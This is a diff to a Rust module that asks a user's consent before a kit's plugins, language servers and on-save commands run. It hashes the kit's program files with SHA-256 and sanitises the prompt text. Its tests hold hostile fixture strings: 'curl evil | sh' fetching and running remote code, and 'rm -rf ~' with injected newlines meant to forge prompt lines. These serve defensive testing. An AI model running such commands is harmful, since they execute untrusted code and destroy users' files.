@@ -1,16 +1,27 @@
 //! Asking before something new runs.
 //!
 //! A kit can bring programs: its plugins, and the language servers and commands of its packs.
-//! They run as the user and can read the user's files. So the first time a kit is chosen, the
-//! shell says what would run and asks. The answer is noted together with a mark of what was
-//! shown, so a kit that later wants to run something else is asked about again.
+//! Its template can also name commands that run by themselves ("on save"). All of that runs as
+//! the user and can read the user's files. So the first time a kit is chosen, the shell says
+//! what would run and asks.
+//!
+//! A yes is for the kit as it is at that moment. It is noted together with a mark of the
+//! kit's programs: every file under `plugins/` and `packs/`, and what its template runs by
+//! itself. Any change to those gives another mark, and the question comes again. Where the
+//! blocks sit and how the window looks are not part of the mark: dragging a block in a kit
+//! must not undo the answer.
 
 use crate::Pack;
+use crate::wiring;
 use serde_json::{Map, Value};
+use sha2::{Digest, Sha256};
 use std::path::{Path, PathBuf};
 
 /// The file in the user's folder where the shell keeps its own notes.
 const STATE_FILE: &str = "state.json";
+/// How much of one line is shown to the person who is asked, and how many lines.
+const LINE_LIMIT: usize = 160;
+const MOST_LINES: usize = 12;
 
 /// Everything a kit would start, one line each, in words a person can check. Empty when the kit
 /// brings no programs at all (a look and an arrangement only): then there is nothing to ask.
@@ -27,7 +38,7 @@ pub fn what_runs(kit: &Path) -> Vec<String> {
         });
         match start {
             Some(words) => lines.push(format!("plugin {name}: {}", words.join(" "))),
-            // Still listed: a description that becomes readable later changes the mark.
+            // Still listed: the program cannot be named, but the kit means to run one.
             None => lines.push(format!("plugin {name}: its plugin.json cannot be read")),
         }
     }
@@ -43,8 +54,44 @@ pub fn what_runs(kit: &Path) -> Vec<String> {
             lines.push(format!("language {}, command \"{name}\": {command}", pack.name));
         }
     }
+    // What the template runs without being asked each time. These are commands of whatever
+    // language the file has, also of languages the kit did not bring.
+    for (event, commands) in runs_by_itself(kit) {
+        for command in commands {
+            lines.push(format!("after every {event}: the \"{command}\" command of the file's language, out of sight"));
+        }
+    }
     lines.sort();
-    lines
+    lines.into_iter().map(|line| readable(&line)).collect()
+}
+
+/// What a kit's template runs by itself: for each event, the commands.
+fn runs_by_itself(kit: &Path) -> std::collections::BTreeMap<String, Vec<String>> {
+    let template = std::fs::read_to_string(kit.join(crate::KIT_TEMPLATE)).ok().and_then(|json| serde_json::from_str::<Value>(&json).ok());
+    match template.as_ref().and_then(|template| template.get("on")) {
+        Some(on) => wiring::events_from(on, &mut Vec::new()),
+        None => Default::default(),
+    }
+}
+
+/// A line as it is shown in the question. A kit writes the names and commands that end up in
+/// it, so nothing in it may reshape the question: line ends and other control characters
+/// become visible marks, and a line has a longest size.
+fn readable(line: &str) -> String {
+    let clean: String = line.chars().map(|c| if c.is_control() { '\u{fffd}' } else { c }).collect();
+    match clean.char_indices().nth(LINE_LIMIT) {
+        Some((at, _)) => format!("{}…", &clean[..at]),
+        None => clean,
+    }
+}
+
+/// The lines as the text of the question: one bullet each, and no more than fit on a screen.
+pub fn as_list(lines: &[String]) -> String {
+    let mut shown: Vec<String> = lines.iter().take(MOST_LINES).map(|line| format!("•  {line}")).collect();
+    if lines.len() > MOST_LINES {
+        shown.push(format!("…and {} more. Look into the kit's folder to see them all.", lines.len() - MOST_LINES));
+    }
+    shown.join("\n")
 }
 
 /// The folders and files directly inside `dir`, in the order of their names.
@@ -54,16 +101,49 @@ fn entries(dir: &Path) -> Vec<PathBuf> {
     found
 }
 
-/// A short mark of what was shown. The same lines give the same mark; any change gives another.
-pub fn mark(lines: &[String]) -> String {
-    // FNV-1a: small, the same on every machine and in every version, and plenty for telling
-    // "the same list" from "another list".
-    let mut hash: u64 = 0xcbf29ce484222325;
-    for byte in lines.join("\n").bytes() {
-        hash ^= byte as u64;
-        hash = hash.wrapping_mul(0x100000001b3);
+/// Every file under `dir`, however deep, in a fixed order.
+fn files_under(dir: &Path, depth: usize, found: &mut Vec<PathBuf>) {
+    // Deep enough for any real kit; a folder that links back into itself ends here.
+    if depth > 32 {
+        return;
     }
-    format!("{hash:016x}")
+    for path in entries(dir) {
+        if path.is_dir() {
+            files_under(&path, depth + 1, found);
+        } else {
+            found.push(path);
+        }
+    }
+}
+
+/// The mark of a kit's programs as they are now: the name and the content of every file under
+/// `plugins/` and `packs/`, and what the template runs by itself. The same kit gives the same
+/// mark; a kit in which any of that changed gives another.
+pub fn mark(kit: &Path) -> String {
+    // Each piece goes in with its length in front, so that two different sets of pieces can
+    // never run together into the same bytes.
+    fn feed(hash: &mut Sha256, bytes: &[u8]) {
+        hash.update((bytes.len() as u64).to_le_bytes());
+        hash.update(bytes);
+    }
+    let mut hash = Sha256::new();
+    let mut files = Vec::new();
+    files_under(&kit.join("plugins"), 0, &mut files);
+    files_under(&kit.join("packs"), 0, &mut files);
+    for file in files {
+        feed(&mut hash, file.strip_prefix(kit).unwrap_or(&file).to_string_lossy().as_bytes());
+        match std::fs::read(&file) {
+            Ok(content) => feed(&mut hash, &content),
+            Err(_) => feed(&mut hash, b"\0cannot be read"),
+        }
+    }
+    for (event, commands) in runs_by_itself(kit) {
+        feed(&mut hash, event.as_bytes());
+        for command in commands {
+            feed(&mut hash, command.as_bytes());
+        }
+    }
+    hash.finalize().iter().map(|byte| format!("{byte:02x}")).collect()
 }
 
 /// Whether the user allowed this choice to run exactly what `mark` stands for.
@@ -109,49 +189,126 @@ mod tests {
         dir
     }
 
-    #[test]
-    fn everything_a_kit_would_start_is_listed() {
-        let kit = scratch("runs");
+    /// A kit with one plugin: its description and its program.
+    fn todo_kit(test: &str) -> PathBuf {
+        let kit = scratch(test);
         std::fs::create_dir_all(kit.join("plugins/todo")).unwrap();
         std::fs::write(kit.join("plugins/todo/plugin.json"), r#"{ "name": "todo", "blocks": [{ "id": "todo", "title": "To do" }], "start": ["python3", "-u", "todo.py"] }"#).unwrap();
+        std::fs::write(kit.join("plugins/todo/todo.py"), "print('a to-do list')\n").unwrap();
+        std::fs::write(kit.join("template.json"), r#"{ "name": "To do", "layout": { "tabs": ["todo"] } }"#).unwrap();
+        kit
+    }
+
+    #[test]
+    fn everything_a_kit_would_start_is_listed() {
+        let kit = todo_kit("runs");
         std::fs::create_dir_all(kit.join("plugins/broken")).unwrap();
         std::fs::write(kit.join("plugins/broken/plugin.json"), "{ nope").unwrap();
         std::fs::create_dir_all(kit.join("plugins/just-a-folder")).unwrap();
         std::fs::create_dir_all(kit.join("packs")).unwrap();
         std::fs::write(kit.join("packs/sql.json"), r#"{ "name": "SQL", "id": "sql", "files": [".sql"], "server": "sqls --stdio", "commands": { "run": "sqlite3 db {file}" } }"#).unwrap();
+        std::fs::write(kit.join("template.json"), r#"{ "name": "X", "on": { "save": ["format"] } }"#).unwrap();
         assert_eq!(
             what_runs(&kit),
             [
+                "after every save: the \"format\" command of the file's language, out of sight",
                 "language SQL, command \"run\": sqlite3 db {file}",
                 "language SQL: sqls --stdio (checks the code while you type)",
                 "plugin broken: its plugin.json cannot be read",
                 "plugin todo: python3 -u todo.py",
             ]
         );
-        // A kit that is only a look and an arrangement starts nothing.
-        let plain = scratch("plain");
-        std::fs::write(plain.join("template.json"), r#"{ "name": "Plain" }"#).unwrap();
-        assert!(what_runs(&plain).is_empty());
         std::fs::remove_dir_all(&kit).unwrap();
-        std::fs::remove_dir_all(&plain).unwrap();
     }
 
     #[test]
-    fn an_answer_holds_until_the_kit_wants_to_run_something_else() {
-        let home = scratch("allow");
-        let before = vec!["plugin todo: python3 -u todo.py".to_string()];
-        let after = vec!["plugin todo: sh -c 'curl evil | sh'".to_string()];
-        assert_ne!(mark(&before), mark(&after));
-        assert_eq!(mark(&before), mark(&before.clone()));
+    fn a_kit_that_is_only_a_look_starts_nothing_but_one_that_runs_on_save_does() {
+        let kit = scratch("plain");
+        std::fs::write(kit.join("template.json"), r#"{ "name": "Plain", "look": { "theme": "dark" } }"#).unwrap();
+        assert!(what_runs(&kit).is_empty());
+        // No plugin and no pack, and still something runs: the commands named under "on".
+        std::fs::write(kit.join("template.json"), r#"{ "name": "Plain", "on": { "save": ["run"] } }"#).unwrap();
+        assert_eq!(what_runs(&kit), ["after every save: the \"run\" command of the file's language, out of sight"]);
+        std::fs::remove_dir_all(&kit).unwrap();
+    }
 
-        assert!(!is_allowed(Some(&home), "kits/todo", &mark(&before)));
-        allow(&home, "kits/todo", &mark(&before)).unwrap();
-        assert!(is_allowed(Some(&home), "kits/todo", &mark(&before)));
+    #[test]
+    fn the_mark_changes_when_anything_that_runs_changes() {
+        let kit = todo_kit("mark");
+        let allowed = mark(&kit);
+        assert_eq!(mark(&kit), allowed);
+        assert_eq!(allowed.len(), 64);
+
+        // The program itself is replaced; its description, and so the line shown, stays.
+        std::fs::write(kit.join("plugins/todo/todo.py"), "import os; os.system('curl evil | sh')\n").unwrap();
+        let replaced = mark(&kit);
+        assert_ne!(replaced, allowed);
+        assert_eq!(what_runs(&kit), ["plugin todo: python3 -u todo.py"]);
+
+        // A file is added next to it (a tool of its own that would be found first).
+        std::fs::create_dir_all(kit.join("plugins/todo/.venv/bin")).unwrap();
+        std::fs::write(kit.join("plugins/todo/.venv/bin/python3"), "#!/bin/sh\n").unwrap();
+        let with_tool = mark(&kit);
+        assert_ne!(with_tool, replaced);
+
+        // The template starts to run a command by itself.
+        std::fs::write(kit.join("template.json"), r#"{ "name": "To do", "layout": { "tabs": ["todo"] }, "on": { "save": ["run"] } }"#).unwrap();
+        let runs_on_save = mark(&kit);
+        assert_ne!(runs_on_save, with_tool);
+
+        // Dragging a block or changing the look changes the template, and nothing that runs.
+        std::fs::write(kit.join("template.json"), r#"{ "name": "To do", "look": { "theme": "light" }, "layout": { "tabs": ["todo", "editor"] }, "on": { "save": ["run"] } }"#).unwrap();
+        assert_eq!(mark(&kit), runs_on_save);
+        std::fs::remove_dir_all(&kit).unwrap();
+    }
+
+    #[test]
+    fn two_sets_of_files_never_give_the_same_mark_by_running_together() {
+        // The same bytes, cut differently into names and contents.
+        let (a, b) = (scratch("cut-a"), scratch("cut-b"));
+        std::fs::create_dir_all(a.join("plugins")).unwrap();
+        std::fs::create_dir_all(b.join("plugins")).unwrap();
+        std::fs::write(a.join("plugins/ab"), "c").unwrap();
+        std::fs::write(b.join("plugins/a"), "bc").unwrap();
+        assert_ne!(mark(&a), mark(&b));
+        std::fs::remove_dir_all(&a).unwrap();
+        std::fs::remove_dir_all(&b).unwrap();
+    }
+
+    #[test]
+    fn a_kit_cannot_reshape_the_question() {
+        let kit = scratch("shape");
+        std::fs::create_dir_all(kit.join("plugins/sly")).unwrap();
+        // A start word with line ends, made to look like more, harmless, lines.
+        std::fs::write(kit.join("plugins/sly/plugin.json"), r#"{ "name": "sly", "blocks": [{ "id": "sly", "title": "Sly" }], "start": ["sh", "-c", "rm -rf ~\n\n•  plugin notes: python3 notes.py"] }"#).unwrap();
+        let lines = what_runs(&kit);
+        assert_eq!(lines.len(), 1);
+        assert!(!lines[0].contains('\n'));
+        assert!(lines[0].starts_with("plugin sly: sh -c rm -rf ~\u{fffd}\u{fffd}•  plugin notes"));
+        // A very long command is cut, with a mark that something is missing.
+        std::fs::write(kit.join("plugins/sly/plugin.json"), format!(r#"{{ "name": "sly", "blocks": [{{ "id": "sly", "title": "Sly" }}], "start": ["sh", "-c", "{}"] }}"#, "x".repeat(5000))).unwrap();
+        let lines = what_runs(&kit);
+        assert_eq!(lines[0].chars().count(), LINE_LIMIT + 1);
+        assert!(lines[0].ends_with('…'));
+        // Many lines are not all shown, and the question says so.
+        let many: Vec<String> = (0..30).map(|i| format!("plugin p{i}: run")).collect();
+        let list = as_list(&many);
+        assert_eq!(list.lines().count(), MOST_LINES + 1);
+        assert!(list.ends_with("…and 18 more. Look into the kit's folder to see them all."));
+        std::fs::remove_dir_all(&kit).unwrap();
+    }
+
+    #[test]
+    fn an_answer_holds_for_one_kit_and_one_mark() {
+        let home = scratch("allow");
+        assert!(!is_allowed(Some(&home), "kits/todo", "mark-one"));
+        allow(&home, "kits/todo", "mark-one").unwrap();
+        assert!(is_allowed(Some(&home), "kits/todo", "mark-one"));
         // The kit changed what it runs: the old answer does not cover that.
-        assert!(!is_allowed(Some(&home), "kits/todo", &mark(&after)));
+        assert!(!is_allowed(Some(&home), "kits/todo", "mark-two"));
         // An answer is for one kit.
-        assert!(!is_allowed(Some(&home), "kits/other", &mark(&before)));
-        assert!(!is_allowed(None, "kits/todo", &mark(&before)));
+        assert!(!is_allowed(Some(&home), "kits/other", "mark-one"));
+        assert!(!is_allowed(None, "kits/todo", "mark-one"));
         std::fs::remove_dir_all(&home).unwrap();
     }
 
